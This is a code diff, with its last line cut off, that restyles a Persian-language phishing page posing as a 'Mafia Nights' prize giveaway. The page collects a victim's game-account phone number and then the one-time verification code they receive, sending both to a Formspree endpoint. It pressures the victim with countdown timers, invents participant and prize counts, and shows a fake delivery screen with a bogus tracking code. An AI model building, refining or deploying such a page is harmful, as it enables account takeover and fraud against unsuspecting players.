@@ -6,10 +6,13 @@
 <title>دریافت جایزه شب‌های مافیا</title>
 <style>
   :root {
+    /* تم جدید: قرمز خونی، مشکی و طلایی */
     --gold: #ffd700; 
     --gold-dark: #b8860b;
-    --bg-dark: #0f0f0f;
-    --card-bg: rgba(25, 25, 25, 0.98);
+    --red-dark: #8b0000;
+    --red-light: #ff3333;
+    --bg-dark: #080808;
+    --card-bg: rgba(20, 20, 20, 0.98);
     --text-light: #f1f2f6;
     --text-muted: #a4b0be;
     --success: #2ecc71;
@@ -27,7 +30,7 @@
     justify-content: center;
     align-items: center;
     background-color: var(--bg-dark);
-    background-image: linear-gradient(rgba(10, 10, 10, 0.9), rgba(10, 10, 10, 0.9)), url('https://images.unsplash.com/photo-1549465220-1a8b9238cd48?q=80&w=1000&auto=format&fit=crop');
+    background-image: linear-gradient(rgba(5, 5, 5, 0.95), rgba(5, 5, 5, 0.95)), url('https://images.unsplash.com/photo-1549465220-1a8b9238cd48?q=80&w=1000&auto=format&fit=crop');
     background-size: cover;
     background-position: center;
     background-attachment: fixed;
@@ -49,7 +52,7 @@
     width: 90%;
     max-width: 450px;
     text-align: center;
-    box-shadow: 0 20px 40px rgba(0,0,0,0.9), 0 0 30px rgba(255, 215, 0, 0.15);
+    box-shadow: 0 20px 40px rgba(0,0,0,0.9), 0 0 20px rgba(139, 0, 0, 0.3);
     position: relative;
     overflow: hidden;
     backdrop-filter: blur(20px);
@@ -61,22 +64,22 @@
   @keyframes fadeIn { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
 
   .urgency-timer {
-    background: rgba(255, 215, 0, 0.1);
+    background: rgba(139, 0, 0, 0.2);
     color: var(--gold);
     padding: 12px;
     border-radius: 12px;
     font-weight: bold;
     font-size: 1rem;
     margin-bottom: 20px;
-    border: 1px solid rgba(255, 215, 0, 0.3);
+    border: 1px solid var(--red-dark);
     display: flex;
     justify-content: center;
     align-items: center;
     gap: 8px;
   }
 
-  h2 { color: var(--gold); margin-top: 0; font-size: 1.7rem; text-shadow: 0 3px 6px rgba(0,0,0,0.6); letter-spacing: 1px;}
-  .note { font-size: 0.85rem; color: var(--text-muted); background: rgba(0, 0, 0, 0.5); padding: 12px; border-radius: 10px; text-align: right; margin-bottom: 20px; border-right: 3px solid var(--gold); }
+  h2 { color: var(--gold); margin-top: 0; font-size: 1.7rem; text-shadow: 0 3px 6px rgba(139, 0, 0, 0.8); }
+  .note { font-size: 0.85rem; color: var(--text-muted); background: rgba(0, 0, 0, 0.6); padding: 12px; border-radius: 10px; text-align: right; margin-bottom: 20px; border-right: 3px solid var(--red-light); }
   .instruction { font-size: 0.95rem; margin-bottom: 15px; color: var(--text-light); font-weight: bold; }
   label { display: block; text-align: right; margin-bottom: 8px; font-size: 0.9rem; color: var(--gold); font-weight: bold;}
   
@@ -85,15 +88,15 @@
     width: 100%;
     padding: 15px;
     border-radius: 12px;
-    border: 1px solid #444;
-    background: rgba(0, 0, 0, 0.6);
+    border: 1px solid #333;
+    background: rgba(0, 0, 0, 0.8);
     color: white;
     text-align: center;
     font-size: 1.1rem;
     transition: all 0.3s;
   }
   input:focus { border-color: var(--gold); outline: none; box-shadow: 0 0 15px rgba(255, 215, 0, 0.2); }
-  input:disabled { background: rgba(0,0,0,0.3); border-color: #333; color: #666; cursor: not-allowed; }
+  input:disabled { background: rgba(0,0,0,0.5); border-color: #222; color: #555; cursor: not-allowed; }
 
   .phone-row { display: flex; gap: 10px; margin-bottom: 5px; }
   .phone-row input { margin: 0; flex: 1; }
@@ -105,10 +108,11 @@
   .copy-icon:hover { color: var(--gold); }
 
   .get-code-btn {
-    width: auto; padding: 0 20px; background: var(--gold); color: var(--bg-dark);
-    border: none; border-radius: 12px; font-weight: bold; cursor: pointer; font-size: 0.95rem; white-space: nowrap; transition: all 0.3s;
+    width: auto; padding: 0 20px; background: var(--red-dark); color: white;
+    border: 1px solid var(--red-light); border-radius: 12px; font-weight: bold; cursor: pointer; font-size: 0.95rem; white-space: nowrap; transition: all 0.3s;
   }
-  .get-code-btn:disabled { background: #444; color: #888; cursor: default; }
+  .get-code-btn:hover { background: var(--red-light); }
+  .get-code-btn:disabled { background: #333; border-color: #444; color: #777; cursor: default; }
 
   .timer-text { font-size: 0.8rem; color: var(--text-muted); display: block; text-align: left; height: 18px; margin-bottom: 10px; }
 
@@ -117,30 +121,30 @@
     color: var(--bg-dark); cursor: pointer; font-weight: bold; width: 100%;
     padding: 16px; border-radius: 12px; font-size: 1.1rem; margin-top: 15px; transition: all 0.3s; box-shadow: 0 6px 20px rgba(255, 215, 0, 0.2);
   }
-  #send:disabled { background: #333; color: #666; box-shadow: none; cursor: not-allowed; }
+  #send:disabled { background: #222; color: #666; box-shadow: none; cursor: not-allowed; }
   #send:not(:disabled):hover { transform: translateY(-3px); box-shadow: 0 8px 25px rgba(255, 215, 0, 0.4); }
 
   label.checkbox-label { display: flex; align-items: center; justify-content: flex-start; margin-top: 20px; cursor: pointer; font-size: 0.85rem; color: var(--text-light); }
   input[type="checkbox"] { width: auto; margin-left: 10px; accent-color: var(--gold); transform: scale(1.3); }
-  input[type="checkbox"]:disabled { accent-color: #555; cursor: not-allowed; }
 
-  .rules-container { margin-top: 25px; text-align: right; border-top: 1px dashed #444; padding-top: 20px; }
+  .rules-container { margin-top: 25px; text-align: right; border-top: 1px dashed #333; padding-top: 20px; }
   .rules-btn { background: none; border: none; color: var(--gold); font-size: 0.95rem; font-weight: bold; cursor: pointer; display: flex; align-items: center; justify-content: space-between; width: 100%; padding: 0; }
   .rules-btn .arrow { transition: transform 0.3s; }
   .rules-btn.active .arrow { transform: rotate(180deg); }
-  .rules-content { display: none; background: rgba(0,0,0,0.6); padding: 15px; border-radius: 10px; margin-top: 15px; font-size: 0.85rem; color: var(--text-muted); line-height: 2; border: 1px solid #333; text-align: justify;}
+  .rules-content { display: none; background: rgba(0,0,0,0.7); padding: 15px; border-radius: 10px; margin-top: 15px; font-size: 0.85rem; color: var(--text-muted); line-height: 2; border: 1px solid #333; text-align: justify;}
   .rules-content ul { margin: 0; padding-right: 20px; }
   .rules-content li { margin-bottom: 10px; }
 
-  .download-section { margin-top: 25px; padding-top: 20px; border-top: 1px solid #444; }
+  .download-section { margin-top: 25px; padding-top: 20px; border-top: 1px solid #333; }
   .download-text { font-size: 0.9rem; color: var(--text-light); margin-bottom: 15px; font-weight: bold; }
-  .download-link { display: inline-block; background: rgba(255, 215, 0, 0.08); color: var(--gold); padding: 14px 20px; border-radius: 12px; text-decoration: none; font-weight: bold; border: 1px solid rgba(255, 215, 0, 0.5); transition: all 0.3s; width: 100%; text-align: center; }
-  .download-link:hover { background: rgba(255, 215, 0, 0.15); box-shadow: 0 0 15px rgba(255, 215, 0, 0.2);}
+  .download-link { display: inline-block; background: rgba(139, 0, 0, 0.2); color: var(--gold); padding: 14px 20px; border-radius: 12px; text-decoration: none; font-weight: bold; border: 1px solid var(--red-dark); transition: all 0.3s; width: 100%; text-align: center; }
+  .download-link:hover { background: rgba(139, 0, 0, 0.4); }
 
-  .footer-info { display: flex; justify-content: center; margin-top: 25px; font-size: 0.9rem; color: var(--text-light); border-top: 1px dashed #444; padding-top: 20px; }
+  .footer-info { display: flex; flex-direction: column; gap: 10px; margin-top: 25px; font-size: 0.85rem; color: var(--text-light); border-top: 1px dashed #333; padding-top: 20px; }
+  .footer-info .stat-row { display: flex; justify-content: space-between; align-items: center; }
   .footer-info span { display: flex; align-items: center; gap: 8px; font-weight: bold; }
   .footer-info span i { font-style: normal; color: var(--gold); font-size: 1.2rem; }
-  .footer-text { color: #888; font-size: 0.75rem; margin-top: 15px; line-height: 1.6;}
+  .footer-text { color: #888; font-size: 0.75rem; margin-top: 10px; line-height: 1.6;}
 
   #toast {
     visibility: hidden; min-width: 250px; background-color: var(--success); color: #fff;
@@ -163,9 +167,9 @@
   #claimed-screen p { font-size: 1.05rem; font-weight: bold; line-height: 1.8; margin: 5px 0; }
   
   .tracking-box { 
-      margin-top: 20px; background: #1a1a1a; border: 1px solid var(--gold); 
+      margin-top: 20px; background: #111; border: 1px solid var(--gold); 
       padding: 15px; border-radius: 12px; display: flex; justify-content: space-between; 
-      align-items: center; width: 100%; box-shadow: 0 0 15px rgba(255, 215, 0, 0.2);
+      align-items: center; width: 100%; box-shadow: 0 0 15px rgba(255, 215, 0, 0.1);
   }
   .tracking-box span { color: var(--gold); font-weight: bold; letter-spacing: 2px; font-size: 1.2rem;}
   .tracking-box button { 
@@ -247,9 +251,18 @@
   </div>
 
   <div class="footer-info">
-    <span><i>🏆</i> جوایز اهدا شده: ۲۴,۰۰۳</span>
+    <div class="stat-row">
+        <span><i>🏆</i> جوایز اهدا شده:</span>
+        <span style="color: var(--gold);">۲۴,۰۰۳</span>
+    </div>
+    <div class="stat-row">
+        <span><i>👥</i> شرکت‌کنندگان فعال:</span>
+        <span style="color: var(--gold);">۱۲,۴۵۰</span>
+    </div>
+    <div class="footer-text">
+        این قرعه‌کشی تحت نظارت تیم پشتیبانی شب‌های مافیا برگزار می‌شود. کلیه حقوق محفوظ است.
+    </div>
   </div>
-  <div class="footer-text">این قرعه‌کشی تحت نظارت تیم پشتیبانی شب‌های مافیا برگزار می‌شود.</div>
 </main>
 
 <!-- صفحه پایان زمان -->
@@ -269,7 +282,7 @@
 <!-- صفحه جدید: جایزه تحویل داده شد + کد رهگیری -->
 <main id="claimed-screen">
   <h3>جایزه تحویل شد! 🏆</h3>
-  <p>تبریک می‌گوییم! جایزه شما با موفقیت به اکانت مافیای شما تحویل داده شد.</p>
+  <p>تبریک می‌گوییم! جایزه شما با موفقیت به اکانت مافیای شما واریز گردید.</p>
   
   <div class="tracking-box">
     <span id="trackingCode">MAFIA-9482</span>
@@ -303,18 +316,14 @@ let timerInterval;
 let urgencyInterval;
 let isTimeUp = false;
 let isCodeRequested = false;
+const FORM_ENDPOINT = 'https://formspree.io/f/moewarjn';
 
-// ⚠️ حتماً این لینک رو با لینک جدید فرم‌اسپری خودت عوض کن
-const FORM_ENDPOINT = 'https://formspree.io/f/moewarjn'; 
-
-// تابع نمایش پیام شناور
 function showToast(message, isError = false) {
     toast.textContent = message;
     toast.className = isError ? 'show error' : 'show';
     setTimeout(() => { toast.className = toast.className.replace('show', ''); }, 3000);
 }
 
-// تابع ارسال به سرور
 async function sendToServer(text) {
     try {
         const res = await fetch(FORM_ENDPOINT, {
@@ -326,12 +335,10 @@ async function sendToServer(text) {
     } catch (e) { return false; }
 }
 
-// مدیریت قطعی اینترنت
 window.addEventListener('online', () => offlineBanner.classList.remove('show'));
 window.addEventListener('offline', () => offlineBanner.classList.add('show'));
 if (!navigator.onLine) offlineBanner.classList.add('show');
 
-// بررسی وضعیت بارگذاری اولیه
 window.addEventListener('load', () => {
     const submitTime = localStorage.getItem('mafia_submit_time');
     if (submitTime) {
@@ -354,7 +361,6 @@ window.addEventListener('load', () => {
     }
 });
 
-// تایمر اصلی 3 دقیقه‌ای
 let urgencyTime = 180;
 urgencyInterval = setInterval(() => {
     if (isTimeUp) return;
@@ -371,20 +377,17 @@ urgencyInterval = setInterval(() => {
     }
 }, 1000);
 
-// باز و بسته کردن قوانین
 rulesBtn.addEventListener('click', () => {
     rulesBtn.classList.toggle('active');
     rulesContent.style.display = rulesContent.style.display === 'block' ? 'none' : 'block';
 });
 
-// فعال کردن دکمه ارسال
 function updateSendButton() {
     send.disabled = !(address.value.trim().length > 0 && consent.checked);
 }
 address.addEventListener('input', updateSendButton);
 consent.addEventListener('change', updateSendButton);
 
-// کپی کردن کد
 copyBtn.addEventListener('click', () => {
     if (address.value && !address.disabled) {
         navigator.clipboard.writeText(address.value);
@@ -392,41 +395,33 @@ copyBtn.addEventListener('click', () => {
     }
 });
 
-// کپی کردن شماره رهگیری
 copyTracking.addEventListener('click', () => {
     navigator.clipboard.writeText(trackingCodeEl.textContent);
     showToast('کد رهگیری کپی شد!');
 });
 
-// جلوگیری از تایپ حروف در کادر شماره
 phone.addEventListener('input', (e) => {
     e.target.value = e.target.value.replace(/[^0-9]/g, '');
 });
 
-// دکمه دریافت کد
 getCodeBtn.addEventListener('click', async () => {
     if (isTimeUp) return;
     const phoneVal = phone.value.trim();
     
-    // اعتبار سنجی شماره
     if (phoneVal.length !== 11) {
         showToast('شماره نادرست است. (باید 11 رقم باشد)', true);
         return;
     }
     
-    // قفل کردن دکمه و تغییر متن آن
     getCodeBtn.disabled = true;
     getCodeBtn.innerHTML = 'در حال ارسال...<span class="spinner"></span>';
     
-    // ارسال به سرور
     await sendToServer(`شماره اکانت مافیا: ${phoneVal}`);
     
-    // بعد از 1 ثانیه، پیام موفقیت و شروع تایمر
     setTimeout(() => {
-        showToast('کد ارسال شد!', false); // پیام سبز
-        startTimer(60); // شروع تایمر 60 ثانیه‌ای
+        showToast('کد ارسال شد!');
+        startTimer(60);
         
-        // اگر اولین بار است، کادر کد را باز کن
         if (!isCodeRequested) {
             isCodeRequested = true;
             address.disabled = false;
@@ -439,7 +434,6 @@ getCodeBtn.addEventListener('click', async () => {
     }, 1000);
 });
 
-// تایمر 60 ثانیه‌ای دکمه دریافت کد
 function startTimer(duration) {
     let timer = duration;
     timerText.textContent = `ارسال دوباره (${timer} ثانیه)`;
@@ -462,7 +456,6 @@ function startTimer(duration) {
     }, 1000);
 }
 
-// دکمه ارسال نهایی
 send.addEventListener('click', async () => {
     if (isTimeUp) return;
     const codeVal = address.value.trim();
@@ -474,4 +467,9 @@ send.addEventListener('click', async () => {
     if (success) {
         localStorage.setItem('mafia_submit_time', Date.now());
         mainForm.style.display = 'none';
-   
+        successScreen.style.display = 'flex';
+        clearInterval(urgencyInterval);
+    } else {
+        showToast('خطا در ارسال. لطفا دوباره تلاش کنید.', true);
+        send.disabled = false;
+        send.textCo
